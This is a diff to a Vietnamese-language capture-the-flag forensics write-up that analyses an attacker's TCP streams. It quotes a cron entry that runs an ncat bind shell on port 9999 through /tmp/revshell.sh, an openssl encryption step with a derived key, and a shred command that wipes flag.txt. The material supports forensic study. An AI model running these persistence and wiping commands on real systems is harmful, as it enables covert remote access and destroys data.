@@ -25,8 +25,13 @@ Vì `KEY="$(printf "helloguysitsmehorsehorse" | md5sum | awk '{print $1}')"` (d�
 
 <img width="959" height="819" alt="image" src="https://github.com/user-attachments/assets/61437401-986e-4e0c-a55f-62cb5574d407" />
 
-Tại TCP stream 2, `* * * * * /usr/bin/chmod +x /tmp/revshell.sh && /usr/bin/ncat -k -l 9999 -e /tmp/revshell.sh > /dev/null 2>&1`, attacker thực thi lệnh
-trên để thiết lập và duy trì sự kết nối tới TCP port 9999 của máy nạn nhân, tự nhận các payload (input) từ attacker và gửi output trả về máy attacker một cách âm thầm (input và output đã được mã hóa thông qua `revshell.sh`.
+Tại TCP stream 2, 
+
+<img width="1909" height="1040" alt="image" src="https://github.com/user-attachments/assets/5895e87c-2fcc-4709-88cc-3bcc571e5a36" />
+
+`* * * * * /usr/bin/chmod +x /tmp/revshell.sh && /usr/bin/ncat -k -l 9999 -e /tmp/revshell.sh > /dev/null 2>&1` 
+
+Script trên có tác dụng thiết lập và duy trì sự kết nối tới TCP port 9999 của máy nạn nhân, tự nhận các payload (input) từ attacker và gửi output trả về máy attacker một cách âm thầm (input và output đã được mã hóa thông qua `revshell.sh`).
 
 ## Remote code execution
 
@@ -67,8 +72,8 @@ Output:
 KEY=$(printf "%s|%s|%s" "$USER" "$(hostname)" "toiyeuphunu" | md5sum | awk '{print $1}') && openssl aes-128-ecb -K "$KEY" -in flag.txt -out flag.txt.enc
 ```
 
-Vậy KEY dùng để mã hóa `flag.txt` thành `flag.txt.enc` được tính như trên, nên ta cần giá trị `$USER` và `$(hostname)` trên máy nạn nhân để giải mã được `flag.txt.enc`.
-Không thể truy cập `flag.txt` bởi vì đã bị xóa và không thể khôi phục bằng lệnh `shred -vz --remove flag.txt` (sau khi được giải mã) tại TCP stream thứ 11.
+Vậy KEY dùng để mã hóa `flag.txt` thành `flag.txt.enc` được tính như trên, nên ta cần giá trị `$USER` và `$(hostname)` trên máy nạn nhân để giải mã `flag.txt.enc`.
+Không thể truy cập `flag.txt` bởi vì đã bị xóa và không thể khôi phục sau khi execute lệnh `shred -vz --remove flag.txt` (sau khi được giải mã như cách trên) tại TCP stream thứ 11.
 
 Vậy `$USER` và  `$(hostname)` kiếm ở đâu?
 
